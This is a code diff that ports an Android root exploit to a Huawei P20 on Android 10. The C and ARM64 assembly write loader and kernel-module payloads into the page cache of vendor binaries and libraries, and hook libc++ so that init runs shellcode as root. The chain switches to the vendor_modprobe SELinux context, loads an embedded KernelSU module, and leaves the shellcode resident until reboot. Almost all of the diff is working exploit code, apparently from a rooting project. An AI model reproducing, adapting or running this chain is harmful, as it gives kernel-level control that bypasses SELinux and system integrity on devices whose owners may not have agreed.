@@ -1,0 +1,1335 @@
+--- a/app/src/main/jni/exp.c
++++ b/p20-eml/src/exp.c
+@@ -15,11 +15,37 @@
+ #include <sys/utsname.h>
+ #include <netinet/in.h>
+ #include <arpa/inet.h>
++#include <dirent.h>
+ #include "aes256.h"
+ 
++/* P20 patch: bionic provides TEMP_FAILURE_RETRY, musl (this build) does not. */
++#ifndef TEMP_FAILURE_RETRY
++#define TEMP_FAILURE_RETRY(exp) ({ typeof(exp) _rc; do { _rc = (exp); } while (_rc == -1 && errno == EINTR); _rc; })
++#endif
++
++static int g_direct;   /* P20 patch: 1 = untrusted_app can read vendor_file directly */
++
+ #define eos(s) (s + strlen(s))
+ 
+-static const char kCrashDump[] = "/apex/com.android.runtime/bin/crash_dump64";
++/* P20 patch: upstream hardcodes the Android 11+ runtime-APEX path.  On the
++ * P20 (Android 10) crash_dump64 may live in /system/bin instead, and on
++ * P20's SELinux policy untrusted_app can read vendor_file directly, so the
++ * bridge is optional.  Resolve it at runtime and only use it if direct
++ * access fails. */
++static const char *kCrashDump = NULL;
++
++static const char *detect_crash_dump(void)
++{
++    static const char *const cands[] = {
++        "/apex/com.android.runtime/bin/crash_dump64",
++        "/system/bin/crash_dump64",
++    };
++    for (size_t i = 0; i < sizeof(cands) / sizeof(cands[0]); i++) {
++        if (access(cands[i], F_OK) == 0)
++            return cands[i];
++    }
++    return NULL;
++}
+ static char    *libcxx_ko_target;
+ 
+ static int      g_encap_port;
+@@ -33,7 +59,7 @@
+     uint8_t     tramp_orig[16];
+     uint64_t    shell_off;
+     uint32_t    shell_padded;
+-    char        shell_orig[1024];
++    char        shell_orig[4096];
+     int         valid;
+ };
+ 
+@@ -58,6 +84,7 @@
+  */
+ static int spawn_crash_dump(off_t offset, int write_fd, int target_fd, const char *mode)
+ {
++    if (!kCrashDump) { printf("crash_dump64 not found\n"); return -1; }
+     char offstr[24];
+     snprintf(offstr, sizeof(offstr), "%ld", (long)offset);
+     int pid = (int)syscall(__NR_clone, SIGCHLD | CLONE_VFORK | CLONE_VM, 0, 0, 0, 0);
+@@ -242,24 +269,13 @@
+ extern char libcxx_first_inst_copy[];
+ extern uint32_t libcxx_ko_target_off;
+ 
++/* P20 patch: upstream embeds eight GKI dfroot.ko images.  P20 is 4.14.116
++ * (non-GKI), so this build embeds the KirinSU/KernelSU LKM built from
++ * ksu_noh_p20 for that exact kernel instead. */
+ asm(
+     ".section .rodata\n"
+-    ".global dfroot_ko_12_5_10_start\n.global dfroot_ko_12_5_10_end\n"
+-    "dfroot_ko_12_5_10_start:\n.incbin \"ko/dfroot-android12-5.10.ko\"\ndfroot_ko_12_5_10_end:\n"
+-    ".global dfroot_ko_13_5_10_start\n.global dfroot_ko_13_5_10_end\n"
+-    "dfroot_ko_13_5_10_start:\n.incbin \"ko/dfroot-android13-5.10.ko\"\ndfroot_ko_13_5_10_end:\n"
+-    ".global dfroot_ko_13_5_15_start\n.global dfroot_ko_13_5_15_end\n"
+-    "dfroot_ko_13_5_15_start:\n.incbin \"ko/dfroot-android13-5.15.ko\"\ndfroot_ko_13_5_15_end:\n"
+-    ".global dfroot_ko_14_5_15_start\n.global dfroot_ko_14_5_15_end\n"
+-    "dfroot_ko_14_5_15_start:\n.incbin \"ko/dfroot-android14-5.15.ko\"\ndfroot_ko_14_5_15_end:\n"
+-    ".global dfroot_ko_14_6_1_start\n.global dfroot_ko_14_6_1_end\n"
+-    "dfroot_ko_14_6_1_start:\n.incbin \"ko/dfroot-android14-6.1.ko\"\ndfroot_ko_14_6_1_end:\n"
+-    ".global dfroot_ko_15_6_6_start\n.global dfroot_ko_15_6_6_end\n"
+-    "dfroot_ko_15_6_6_start:\n.incbin \"ko/dfroot-android15-6.6.ko\"\ndfroot_ko_15_6_6_end:\n"
+-    ".global dfroot_ko_16_6_12_start\n.global dfroot_ko_16_6_12_end\n"
+-    "dfroot_ko_16_6_12_start:\n.incbin \"ko/dfroot-android16-6.12.ko\"\ndfroot_ko_16_6_12_end:\n"
+-    ".global dfroot_ko_17_6_18_start\n.global dfroot_ko_17_6_18_end\n"
+-    "dfroot_ko_17_6_18_start:\n.incbin \"ko/dfroot-android17-6.18.ko\"\ndfroot_ko_17_6_18_end:\n"
++    ".global p20_ko_start\n.global p20_ko_end\n"
++    "p20_ko_start:\n.incbin \"ko/kernelsu-p20.ko\"\np20_ko_end:\n"
+ );
+ 
+ asm(
+@@ -268,28 +284,26 @@
+     "splice_helper_start:\n.incbin \"splicehelper\"\nsplice_helper_end:\n"
+ );
+ 
+-extern char dfroot_ko_12_5_10_start[], dfroot_ko_12_5_10_end[];
+-extern char dfroot_ko_13_5_10_start[], dfroot_ko_13_5_10_end[];
+-extern char dfroot_ko_13_5_15_start[], dfroot_ko_13_5_15_end[];
+-extern char dfroot_ko_14_5_15_start[], dfroot_ko_14_5_15_end[];
+-extern char dfroot_ko_14_6_1_start[],  dfroot_ko_14_6_1_end[];
+-extern char dfroot_ko_15_6_6_start[],  dfroot_ko_15_6_6_end[];
+-extern char dfroot_ko_16_6_12_start[], dfroot_ko_16_6_12_end[];
+-extern char dfroot_ko_17_6_18_start[], dfroot_ko_17_6_18_end[];
++extern char p20_ko_start[], p20_ko_end[];
+ extern char splice_helper_start[], splice_helper_end[];
+ 
++/* P20 v40: Plan-B loader (v40/loader.c compiled to loader.bin, nostdlib).
++ * Written into the page cache of exec-allowed /vendor/bin files; when the
++ * vendor_modprobe child execve()s them, it runs finit_module -> init_module
++ * and exits with errno, so the wait4 status IS the kernel verdict. */
++asm(
++    ".section .rodata\n"
++    ".global p20_loader_start\n.global p20_loader_end\n"
++    "p20_loader_start:\n.incbin \"loader.bin\"\np20_loader_end:\n"
++);
++
++extern char p20_loader_start[], p20_loader_end[];
++
+ struct KoImage { int android_release, kver_major, kver_minor; const char *start, *end; };
+ 
+ static const struct KoImage *select_ko_image(int andr, int major, int minor) {
+     static const struct KoImage imgs[] = {
+-        {12, 5, 10, dfroot_ko_12_5_10_start, dfroot_ko_12_5_10_end},
+-        {13, 5, 10, dfroot_ko_13_5_10_start, dfroot_ko_13_5_10_end},
+-        {13, 5, 15, dfroot_ko_13_5_15_start, dfroot_ko_13_5_15_end},
+-        {14, 5, 15, dfroot_ko_14_5_15_start, dfroot_ko_14_5_15_end},
+-        {14, 6,  1, dfroot_ko_14_6_1_start,  dfroot_ko_14_6_1_end},
+-        {15, 6,  6, dfroot_ko_15_6_6_start,  dfroot_ko_15_6_6_end},
+-        {16, 6, 12, dfroot_ko_16_6_12_start, dfroot_ko_16_6_12_end},
+-        {17, 6, 18, dfroot_ko_17_6_18_start, dfroot_ko_17_6_18_end},
++        {10, 4, 14, p20_ko_start, p20_ko_end},   /* P20 EML, 4.14.116, Android 10 */
+     };
+     const struct KoImage *fb = NULL;
+     for (size_t i = 0; i < sizeof(imgs)/sizeof(imgs[0]); i++) {
+@@ -304,6 +318,9 @@
+     struct utsname u;
+     if (uname(&u) != 0) return -1;
+     if (sscanf(u.release, "%d.%d", major, minor) != 2) return -1;
++    /* P20 patch: HarmonyOS 3 uname does not contain an "androidN" tag and
++     * this build only ships the 4.14.116 image; avoid the getprop popen. */
++    if (*major == 4 && *minor == 14) { *andr = 10; return 0; }
+     const char *m = strstr(u.release, "android");
+     if (!m) {
+         printf("uname -r is missing Android version, trying getprop\n");
+@@ -359,6 +376,64 @@
+     return 0;
+ }
+ 
++/* P20 v40: Plan-B loader carriers.  The static loader ELF is written into the
++ * page cache of exec-allowed /vendor/bin files so the vendor_modprobe child
++ * executes our own finit_module/init_module code instead of Huawei's silent
++ * toybox.  Carriers are restored in cleanup(). */
++static struct Carrier {
++    const char *path;
++    char *orig;
++    size_t len;
++    int valid;
++} g_carriers[2] = {
++    { "/vendor/bin/bcc", NULL, 0, 0 },
++    { "/vendor/bin/toybox_vendor", NULL, 0, 0 },
++};
++
++static int patch_carriers(void) {
++    size_t llen;
++    char *ldr = pad16(p20_loader_start,
++                      (size_t)(p20_loader_end - p20_loader_start), &llen);
++    if (!ldr) { printf("carrier: pad16 failed\n"); return -1; }
++    int npatched = 0;
++    for (size_t i = 0; i < sizeof(g_carriers)/sizeof(g_carriers[0]); i++) {
++        struct Carrier *c = &g_carriers[i];
++        int fd = open(c->path, O_RDONLY);
++        if (fd < 0) { printf("carrier: %s not readable (skipped)\n", c->path); continue; }
++        struct stat st;
++        if (fstat(fd, &st) != 0 || (size_t)st.st_size < llen) {
++            printf("carrier: %s too small (%ld < %zu, skipped)\n", c->path,
++                   (long)(st.st_size > 0 ? st.st_size : 0), llen);
++            close(fd); continue;
++        }
++        c->orig = malloc(llen);
++        if (!c->orig || pread(fd, c->orig, llen, 0) != (ssize_t)llen) {
++            printf("carrier: %s read failed (skipped)\n", c->path);
++            free(c->orig); c->orig = NULL; close(fd); continue;
++        }
++        close(fd);
++        int ret = patch_file_cbc(c->path, ldr, llen, 0, 0);
++        if (ret) {
++            printf("carrier: %s patch failed: %d\n", c->path, ret);
++            free(c->orig); c->orig = NULL; continue;
++        }
++        c->len = llen; c->valid = 1; npatched++;
++        printf("carrier: %s <- loader.bin (%zu bytes)\n", c->path, llen);
++    }
++    free(ldr);
++    return npatched ? 0 : -1;
++}
++
++static void restore_carriers(void) {
++    for (size_t i = 0; i < sizeof(g_carriers)/sizeof(g_carriers[0]); i++) {
++        struct Carrier *c = &g_carriers[i];
++        if (!c->valid) continue;
++        int ret = patch_file_cbc(c->path, c->orig, c->len, 0, 0);
++        printf("carrier: %s restore %s\n", c->path, ret ? "FAILED" : "OK");
++        free(c->orig); c->orig = NULL; c->valid = 0;
++    }
++}
++
+ static int patch_ko(void) {
+     int andr = 0, major = 0, minor = 0;
+     if (read_device_versions(&andr, &major, &minor) != 0) {
+@@ -374,22 +449,35 @@
+     size_t len;
+     char *buf = pad16(ko->start, (size_t)(ko->end - ko->start), &len);
+     if (!buf) { printf("patch: %s - pad16 alloc failed\n", libcxx_ko_target); return -1; }
+-    printf("patch: %s <- dfroot.ko (%zu bytes)\n", libcxx_ko_target, len);
+-    int ret = patch_file_cbc(libcxx_ko_target, buf, len, 0, 1);
++    /* P20 patch: on Android 10 the app can read vendor_file directly; use
++     * the crash_dump64 bridge only when direct access is denied. */
++    int use_helper = !g_direct;
++    if (use_helper && !kCrashDump) {
++        printf("no direct read of %s and no crash_dump64 bridge\n", libcxx_ko_target);
++        free(buf); return 1;
++    }
++    printf("patch: %s <- kernelsu.ko (%zu bytes, %s)\n", libcxx_ko_target, len,
++           use_helper ? "crash_dump bridge" : "direct");
++    int ret = patch_file_cbc(libcxx_ko_target, buf, len, 0, use_helper);
+     free(buf);
+     if (ret) printf("patch: %s patch failed: %d\n", libcxx_ko_target, ret);
+     return ret;
+ }
+ 
+ static void cleanup(void) {
++    restore_carriers();
+     if (!g_libcxx_r.valid) return;
+     printf("\n=== cleanup ===\n");
+     printf("restoring trampoline in %s\n", g_libcxx_r.lib);
+     patch_file_cbc(g_libcxx_r.lib, (char *)g_libcxx_r.tramp_orig, 16,
+                    (size_t)g_libcxx_r.tramp_aligned, 0);
+-    printf("restoring shellcode in %s\n", g_libcxx_r.lib);
+-    patch_file_cbc(g_libcxx_r.lib, g_libcxx_r.shell_orig, g_libcxx_r.shell_padded,
+-                   (size_t)g_libcxx_r.shell_off, 0);
++    /* P20 patch: DO NOT restore the shellcode cave.  Restoring the cave block
++     * by block while another CPU still has a stale i-cache line or an in-flight
++     * branch into it makes init execute half-restored bytes -> "Attempted to
++     * kill init!" panic.  The cave is unused slack; the shellcode is guarded by
++     * uid==0 && tid==1 && /dev/df40 (O_EXCL) and always runs the original
++     * instruction + jumps back, so leaving it resident until reboot is safe. */
++    printf("shellcode cave left resident (not restored)\n");
+ }
+ 
+ int find_hook_target(const char *lib, const char *sym,
+@@ -469,17 +557,65 @@
+     return 0;
+ }
+ 
+-static const char *detect_ko_target(void) {
++static int can_read_direct(const char *path) {
++    int fd = open(path, O_RDONLY);
++    if (fd < 0) return 0;
++    close(fd);
++    return 1;
++}
++
++/* P20 patch: upstream only probed three hardcoded vendor libs and ignored
++ * their size.  P20 has a different vendor set and the 64 KB KO must fit
++ * into the file, so probe P20's media libs first, then scan /vendor/lib64
++ * for the smallest .so that is large enough. */
++static const char *detect_ko_target(size_t need) {
+     static const char *const candidates[] = {
++        "/vendor/lib64/libstagefright_bufferpool@2.0.1.so",
++        "/vendor/lib64/libstagefright_soft_ac4dec.so",
++        "/vendor/lib64/libstagefright_soft_ddpdec.so",
+         "/vendor/lib64/libbinderdebug.so",
+         "/vendor/lib64/libstagefrighthw.so",
+-        "/vendor/lib64/libstagefright_aidl_bufferpool2.so",
++        "/vendor/lib64/libstagefright_soft_hevcdec.so",
++        "/vendor/lib64/libstagefright_soft_avcdec.so",
++        "/vendor/lib64/libstagefright_soft_mpeg4dec.so",
++        "/vendor/lib64/libstagefright_soft_vpxdec.so",
++        "/vendor/lib64/libstagefright_soft_flacdec.so",
++        "/vendor/lib64/libstagefright_soft_mp3dec.so",
++        "/vendor/lib64/libstagefright_soft_rawdec.so",
++        "/vendor/lib64/libstagefright_soft_g711dec.so",
+     };
+     for (size_t i = 0; i < sizeof(candidates) / sizeof(candidates[0]); i++) {
+-        if (access(candidates[i], F_OK) == 0)
++        struct stat st;
++        if (stat(candidates[i], &st) == 0 && S_ISREG(st.st_mode) &&
++            (size_t)st.st_size >= need)
+             return candidates[i];
+     }
+-    return candidates[0];
++    DIR *d = opendir("/vendor/lib64");
++    if (d) {
++        struct dirent *e;
++        char best[256] = {0};
++        size_t bestsz = 0;
++        while ((e = readdir(d))) {
++            size_t l = strlen(e->d_name);
++            if (l < 4 || strcmp(e->d_name + l - 3, ".so") != 0) continue;
++            char p[320];
++            snprintf(p, sizeof(p), "/vendor/lib64/%s", e->d_name);
++            if (strlen(p) > 63) continue;   /* libcxx.S ko_target slot is 64 B */
++            struct stat st;
++            if (stat(p, &st) != 0 || !S_ISREG(st.st_mode)) continue;
++            if ((size_t)st.st_size < need || (size_t)st.st_size > 2 * 1024 * 1024) continue;
++            if (strstr(e->d_name, "binder") || strstr(e->d_name, "EGL") ||
++                strstr(e->d_name, "GLES") || strstr(e->d_name, "vulkan") ||
++                strstr(e->d_name, "gralloc") || strstr(e->d_name, "gui")) continue;
++            if (!best[0] || (size_t)st.st_size < bestsz) {
++                strncpy(best, p, sizeof(best) - 1);
++                bestsz = (size_t)st.st_size;
++            }
++        }
++        closedir(d);
++        if (best[0]) return strdup(best);
++    }
++    return NULL;
+ }
+ 
+ static int hex_to_bytes(const char *hex, uint8_t *out, size_t len) {
+@@ -525,24 +661,58 @@
+     g_seq         = 1;
+     memcpy(g_aes_key, aes_key, 32);
+ 
+-    const char *ko_target = detect_ko_target();
++    size_t need = ((size_t)(p20_ko_end - p20_ko_start) + 15) & ~(size_t)15;
++    const char *ko_target = detect_ko_target(need);
++    if (!ko_target) { printf("no vendor_file target >= %zu bytes\n", need); return 3; }
+     libcxx_ko_target = libcxx_data + libcxx_ko_target_off;
+     strncpy(libcxx_ko_target, ko_target, 63);
+     libcxx_ko_target[63] = '\0';
++    kCrashDump = detect_crash_dump();
++    g_direct = can_read_direct(ko_target);
++    if (!g_direct && !kCrashDump) { printf("no way to access %s\n", ko_target); return 3; }
+ 
+     printf("=== setup ===\n");
+-    printf("found ko_target: %s\n", ko_target);
++    printf("found ko_target: %s (%s, crash_dump64=%s)\n", ko_target,
++           g_direct ? "direct" : "bridge",
++           kCrashDump ? kCrashDump : "missing");
+     printf("encap port: %d\n", encap_port);
+     printf("spi: 0x%x\n", spi);
+     return 0;
+ }
+ 
++/* P20 patch: the P20 build embeds KirinSU/kernelsu-p20.ko instead of
++ * dfroot.ko, so upstream's /dev/dfm0../dev/dfm6 markers never appear.
++ * ksu_noh's init() writes "done" as the last line of deploy.log once su and
++ * ksud are in place; that is our success marker. */
++static int deploy_log_done(void) {
++    static const char *const paths[] = {
++        "/data/media/0/Download/df9/deploy.log",
++        "/storage/emulated/0/Download/df9/deploy.log",
++    };
++    for (size_t i = 0; i < sizeof(paths) / sizeof(paths[0]); i++) {
++        int fd = open(paths[i], O_RDONLY);
++        if (fd < 0) continue;
++        char buf[1024];
++        ssize_t n = pread(fd, buf, sizeof(buf) - 1, 0);
++        close(fd);
++        if (n <= 0) continue;
++        buf[n] = 0;
++        while (n > 0 && (buf[n - 1] == '\n' || buf[n - 1] == '\r')) n--;
++        if (n >= 4 && memcmp(buf + n - 4, "done", 4) == 0)
++            return 1;
++    }
++    return 0;
++}
++
+ static int exploit(void) {
+     printf("\n=== exploit (patching files) ===\n");
+ 
+     int rc = 3;
+-    if (patch_helper()) goto done;
++    if (!g_direct && patch_helper()) goto done;
+     if (patch_ko()) goto done;
++    /* P20 v40: Plan-B loaders into bcc/toybox_vendor page cache (best effort;
++     * if none is patched the probes still run the real binaries). */
++    patch_carriers();
+     int hook_rc = patch_hook("/system/lib64/libc++.so",
+                              "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
+                              libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
+@@ -567,7 +737,7 @@
+         const char *msg;
+         int         rc;
+     } markers[] = {
+-        { "/dev/df",    "libc++: loading custom module",                    -1 },
++        { "/dev/df40",  "libc++: loading custom module",                    -1 },
+         { "/dev/dfm0",  "kernel module: launching bootstrap",               -1 },
+         { "/dev/dfm1",  "bootstrap: loading app preferences file",          -1 },
+         { "/dev/dfme0", "bootstrap: ERROR - reading prefs failed",           1 },
+@@ -583,8 +753,12 @@
+     };
+     int seen[sizeof(markers)/sizeof(markers[0])] = {0};
+ 
+-    for (int elapsed = 0; elapsed < 10000; elapsed += 10) {
++    for (int elapsed = 0; elapsed < 30000; elapsed += 10) {
+         usleep(10000);
++        if (deploy_log_done()) {
++            printf("kernelsu: deploy done\n");
++            rc = 0; goto done;
++        }
+         for (size_t j = 0; j < sizeof(markers)/sizeof(markers[0]); j++) {
+             if (!seen[j] && access(markers[j].path, F_OK) == 0) {
+                 seen[j] = 1;
+--- a/app/src/main/jni/elf_parser.c
++++ b/p20-eml/src/elf_parser.c
+@@ -2,6 +2,8 @@
+ #include <errno.h>
+ #include <unistd.h>
+ #include <fcntl.h>
++#include <stdint.h>
++#include <sys/types.h>
+ #include <linux/elf.h>
+ #include <stdio.h>
+ 
+--- a/app/src/main/jni/libcxx.S
++++ b/p20-eml/src/libcxx.S
+@@ -1,145 +1,817 @@
+-    .arch armv8-a
+-
+-    .include "include.inc"
+-
+-    .global libcxx_start
+-    .global libcxx_data
+-    .global libcxx_len
+-    .global libcxx_first_inst_copy
++// v40 P20 payload: Plan-B self-loader carriers + clean kernel-log capture.
++//
++// 4.1 on-device kmsg proved SELinux DENIES vendor_modprobe writing to
++// init-created pipes (avc: denied { write } comm="insmod" path="pipe:[...]"),
++// which is why every user-space capture came back empty; toybox itself does
++// print.  So v40 stops capturing user-space output entirely:
++//
++//   main (tid 1): guard /dev/df40 -> df9.t1=v40 -> df9.a0 -> clone(worker) -> return
++//   worker (init domain, forked):
++//       open /dev/null x3, df9.o0; df9.o2=RLIMIT_NOFILE; df9.lk=readlink(insmod)
++//       open /dev/kmsg O_NONBLOCK + lseek END (df9.o4 = open|seek)
++//       probes (each fork; child closes fd 1/2 so writes hit EBADF - no avc
++//         flood; optional attr/exec=vendor_modprobe; execve):
++//         0 /vendor/bin/insmod <ko>   (loader if toybox_vendor was overwritten,
++//                                      else Huawei's silent toybox insmod)
++//         1 /vendor/bin/bcc <ko> 64112 (loader if bcc was overwritten & exec ok)
++//       df9.s<d> = wait4 status; df9.e0 = "<d>|<errno>" on execve failure
++//       kmsg delta: up to 8 records -> df9.k<d>/df9.z<d> (kernel verdict:
++//         avc module_load / read denials, "Invalid module format", HKIP ...)
++//       df9.p0/p1 = first 160 bytes of /proc/modules (kernelsu loaded?)
++//       df9.wn = 1
++//
++// The loader ELF (v40/loader.bin) is embedded by exp.c and written into the
++// page cache of /vendor/bin/bcc and /vendor/bin/toybox_vendor before the hook
++// fires; it runs finit_module then init_module and exits with errno.
+     .data
+ 
++    .data
+ 
++    .global libcxx_data
+ libcxx_data:
+ 
+ mutex_file:
+-    .asciz "/dev/df"
++    .asciz "/dev/df40"
+ selinux_ctx:
+     .asciz "u:r:vendor_modprobe:s0"
+ selinux_ctx_end:
+ attr_exec:
+     .asciz "/proc/self/attr/exec"
+-exe_path:
++p_insmod:
+     .asciz "/vendor/bin/insmod"
++p_sysinsmod:
++    .asciz "/system/bin/insmod"
++p_toybox:
++    .asciz "/vendor/bin/toybox"
++p_toybox_v:
++    .asciz "/vendor/bin/toybox_vendor"
++p_modprobe:
++    .asciz "/vendor/bin/modprobe"
++p_systoybox:
++    .asciz "/system/bin/toybox"
++p_syssh:
++    .asciz "/system/bin/sh"
++p_vsh:
++    .asciz "/vendor/bin/sh"
++s_insmod:
++    .asciz "insmod"
++s_dashc:
++    .asciz "-c"
++s_dashhelp:
++    .asciz "--help"
++s_dashver:
++    .asciz "--version"
++p_bcc:
++    .asciz "/vendor/bin/bcc"
++s_size:
++    .asciz "64112"
++p_modules:
++    .asciz "/proc/modules"
++n_p0:
++    .asciz "df9.p0"
++n_p1:
++    .asciz "df9.p1"
++sc_p0:
++    .asciz "echo P0OK; cat /proc/self/attr/current"
++s_env:
++    .asciz "PATH=/vendor/bin:/system/bin:/sbin"
++n_t1:
++    .asciz "df9.t1"
++v_t1:
++    .asciz "v40"
++n_a0:
++    .asciz "df9.a0"
++n_s0:
++    .asciz "df9.s0"
++n_m0:
++    .asciz "df9.m0"
++n_m1:
++    .asciz "df9.m1"
++n_w0:
++    .asciz "df9.w0"
++n_wn:
++    .asciz "df9.wn"
++n_lk:
++    .asciz "df9.lk"
++n_e0:
++    .asciz "df9.e0"
++p_null:
++    .asciz "/dev/null"
++p_kmsg:
++    .asciz "/dev/kmsg"
++sun_prop:
++    .hword 1
++    .asciz "/dev/socket/property_service"
++    .balign 4
+ ko_target:
+     .ascii "/vendor/lib64/libbinderdebug.so\0"
+-    .skip 32, 0                             /* pad to 64 bytes — longest candidate path */
++    .skip 32, 0                             /* 64-byte slot filled by exp */
+     .balign 4
+     .global libcxx_ko_target_off
+ libcxx_ko_target_off:
+     .int ko_target - libcxx_data
+ 
++    .balign 4
++/* probe table: .word path_off, arg1_off, arg2_off, transition; 0 path ends */
++probe_table:
++    .word p_insmod - libcxx_data, ko_target - libcxx_data, 0, 1
++    .word p_bcc - libcxx_data, ko_target - libcxx_data, s_size - libcxx_data, 1
++    .word 0, 0, 0, 0
++
+     .align 4
+ 
++    .section .data
++    .macro APPHEX8 wreg
++    mov w9, \wreg
++    mov x11, #8
++91:
++    lsr x12, x9, #28
++    and x12, x12, #15
++    cmp x12, #10
++    b.lo 92f
++    add x12, x12, #87
++    b 93f
++92:
++    add x12, x12, #48
++93:
++    strb w12, [x20], #1
++    lsl w9, w9, #4
++    subs x11, x11, #1
++    b.ne 91b
++    .endm
++
++    .macro PUBHEX name, wreg
++    add x20, x28, #184
++    APPHEX8 \wreg
++    strb wzr, [x20]
++    adr x0, \name
++    add x1, x28, #184
++    sub x2, x20, x1
++    bl .Lsendprop
++    .endm
++
++    .global libcxx_start
++    .global libcxx_len
++    .global libcxx_first_inst_copy
++
+ libcxx_start:
+     stp x0, x1, [sp, #-16]!
+     stp x2, x3, [sp, #-16]!
+     stp x4, x5, [sp, #-16]!
+     stp x6, x7, [sp, #-16]!
+     stp x8, x9, [sp, #-16]!
++    stp x10, x11, [sp, #-16]!
++    stp x12, x13, [sp, #-16]!
++    stp x14, x15, [sp, #-16]!
++    stp x16, x17, [sp, #-16]!
++    stp x18, x19, [sp, #-16]!
++    stp x20, x21, [sp, #-16]!
++    stp x22, x23, [sp, #-16]!
++    stp x24, x25, [sp, #-16]!
+     stp x26, x27, [sp, #-16]!
+     stp x28, x29, [sp, #-16]!
+     str x30, [sp, #-16]!
++    sub sp, sp, #1024
++    mov x28, sp
+ 
+-    // Detect root uid = 0
+-    mov     x8, SYS_getuid
+-    svc     0
+-    cbnz    w0, return
+-
+-    // Detect init tid = 1
+-    // We need thread 1 to use the default namespace
+-    mov     x8, SYS_gettid
+-    svc     0
+-    cmp     w0, 1
+-    bne     return
+-
+-    // To avoid later call of hook to execute payload, create file as mutex.
+-    // Mutex: openat(AT_FDCWD, "/dev/df", O_CREAT|O_EXCL|O_CLOEXEC, 0)
+-    mov     x0, -100
+-    adr     x1, mutex_file
+-    movl    x2, (O_CREAT|O_EXCL|O_CLOEXEC)
+-    mov     x3, xzr
+-    mov     x8, #SYS_openat
+-    svc     0
+-
+-    // return if fail to open (file exist)
+-    tbnz    w0, #31, return
+-
+-    sub     sp, sp, 16
+-
+-    // syscall(SYS_gettid);
+-    mov     x8, SYS_gettid
+-    svc     0
+-    str     w0, [sp, 8]
+-
+-    // clone(CLONE_CHILD_SETTID   |
+-    //       CLONE_CHILD_CLEARTID |
+-    //       SIGCHLD, 0, NULL, NULL, &ctid)
+-    mov     x8, SYS_clone
+-    add     x4, sp, 8           // ctid
+-    mov     x3, xzr              // newtls
+-    mov     x2, xzr              // ptid
+-    mov     x1, xzr              // stack
+-    movl    x0, (CLONE_CHILD_SETTID | CLONE_CHILD_CLEARTID | SIGCHLD)
+-    svc     0
+-    str     w0, [sp, 8]         // save id
+-    add     sp, sp, 16
+-
+-    cbnz    w0, return          // parent returns to init
+-
+-    // ── worker child ──────────────────────────────────────────────────────
+-    sub     sp, sp, 32
+-
+-    // Fork grandchild: set SELinux exec context → execve insmod
+-    mov     x0, #SIGCHLD
+-    mov     x1, xzr
+-    mov     x2, xzr
+-    mov     x3, xzr
+-    mov     x4, xzr
+-    mov     x8, #SYS_clone
+-    svc     0
+-    cbnz    w0, myexit
+-
+-    // ── grandchild: insmod the KO as vendor_modprobe ──────────────────────
+-    // open /proc/self/attr/exec
+-    mov     x0, -100
+-    adr     x1, attr_exec
+-    movl    x2, (O_WRONLY|O_CLOEXEC)
+-    mov     x8, #SYS_openat
+-    svc     0
+-    adr     x1, selinux_ctx
+-    mov     x2, selinux_ctx_end - selinux_ctx
+-    mov     x8, #SYS_write
+-    svc     0
+-
+-    // execve("/vendor/bin/insmod", [exe_path, ko_target, NULL], NULL)
+-    adr     x1, exe_path
+-    str     x1, [sp]
+-    adr     x1, ko_target
+-    str     x1, [sp, 8]
+-    str     xzr, [sp, 16]
+-    adr     x0, exe_path
+-    mov     x1, sp
+-    mov     x2, xzr
+-    mov     x8, #SYS_execve
+-    svc     0
+-
+-myexit:
+-    mov     x0, #1
+-    mov     x8, #SYS_exit
+-    svc     0
+-
+-return:
++    mov x8, #174                 // getuid
++    svc #0
++    cbnz w0, ret_common
++
++    mov x8, #178                 // gettid
++    svc #0
++    cmp w0, #1
++    b.ne ret_common
++
++    // guard: openat("/dev/df40", O_WRONLY|O_CREAT|O_EXCL, 0600)
++    mov x0, #-100
++    adr x1, mutex_file
++    mov x2, #0xC1                // O_WRONLY|O_CREAT|O_EXCL
++    mov x3, #0x180               // 0600
++    mov x8, #56
++    svc #0
++    tbnz w0, #31, ret_common
++
++    // df9.t1 = v40
++    adr x0, n_t1
++    adr x1, v_t1
++    mov x2, #3
++    bl .Lsendprop
++
++    // existence bitmask: faccessat(AT_FDCWD, path, F_OK, 0)
++    mov x21, #0
++    mov x0, #-100
++    adr x1, p_insmod
++    mov x2, #0
++    mov x3, #0
++    mov x8, #48
++    svc #0
++    cmp w0, #0
++    b.ne 1f
++    orr x21, x21, #1
++1:
++    mov x0, #-100
++    adr x1, p_modprobe
++    mov x2, #0
++    mov x3, #0
++    mov x8, #48
++    svc #0
++    cmp w0, #0
++    b.ne 2f
++    orr x21, x21, #2
++2:
++    mov x0, #-100
++    adr x1, p_toybox
++    mov x2, #0
++    mov x3, #0
++    mov x8, #48
++    svc #0
++    cmp w0, #0
++    b.ne 3f
++    orr x21, x21, #4
++3:
++    mov x0, #-100
++    adr x1, p_toybox_v
++    mov x2, #0
++    mov x3, #0
++    mov x8, #48
++    svc #0
++    cmp w0, #0
++    b.ne 4f
++    orr x21, x21, #8
++4:
++    mov x0, #-100
++    adr x1, p_sysinsmod
++    mov x2, #0
++    mov x3, #0
++    mov x8, #48
++    svc #0
++    cmp w0, #0
++    b.ne 5f
++    orr x21, x21, #16
++5:
++    mov x0, #-100
++    adr x1, p_systoybox
++    mov x2, #0
++    mov x3, #0
++    mov x8, #48
++    svc #0
++    cmp w0, #0
++    b.ne 6f
++    orr x21, x21, #32
++6:
++    mov x0, #-100
++    adr x1, p_syssh
++    mov x2, #0
++    mov x3, #0
++    mov x8, #48
++    svc #0
++    cmp w0, #0
++    b.ne 7f
++    orr x21, x21, #64
++7:
++    mov x0, #-100
++    adr x1, p_vsh
++    mov x2, #0
++    mov x3, #0
++    mov x8, #48
++    svc #0
++    cmp w0, #0
++    b.ne 8f
++    orr x21, x21, #128
++8:
++    PUBHEX n_a0, w21
++
++    // fork worker: parent (init) returns, child continues as worker
++    mov x0, #17
++    mov x1, xzr
++    mov x2, xzr
++    mov x3, xzr
++    mov x4, xzr
++    mov x8, #220
++    svc #0
++    cbnz w0, ret_common
++
++// ---------------- worker (init domain) ----------------
++worker:
++    // three /dev/null opens; store rc at x28+448/452/456
++    mov x0, #-100
++    adr x1, p_null
++    mov x2, #2
++    mov x3, #0
++    mov x8, #56
++    svc #0
++    str w0, [x28, #768]
++    mov x0, #-100
++    adr x1, p_null
++    mov x2, #2
++    mov x3, #0
++    mov x8, #56
++    svc #0
++    str w0, [x28, #772]
++    mov x0, #-100
++    adr x1, p_null
++    mov x2, #2
++    mov x3, #0
++    mov x8, #56
++    svc #0
++    str w0, [x28, #776]
++
